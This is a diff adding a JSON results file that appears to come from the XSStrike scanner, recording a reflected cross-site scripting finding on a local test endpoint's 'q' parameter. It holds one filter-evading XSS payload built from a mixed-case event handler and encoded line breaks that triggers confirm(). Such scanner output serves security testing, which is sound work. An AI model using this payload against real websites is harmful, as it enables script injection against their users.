@@ -1,0 +1,24 @@
+[
+  {
+    "injection_point": "http://localhost:8888/xss/reflect",
+    "base_url": "http://localhost:8888/xss/reflect",
+    "path": "/xss/reflect",
+    "parameter": "q",
+    "best_payload": "<a%0dOnpOintErEntER%0a=%0aconfirm()//v3dm0s",
+    "severity": "Unknown",
+    "type": "",
+    "confidence": 10,
+    "source": "XSStrike",
+    "evidence": "",
+    "cwe": "",
+    "method": "GET",
+    "total_payloads": 1,
+    "sources": [
+      "XSStrike"
+    ],
+    "score": 45,
+    "all_payloads": [
+      "<a%0dOnpOintErEntER%0a=%0aconfirm()//v3dm0s"
+    ]
+  }
+]
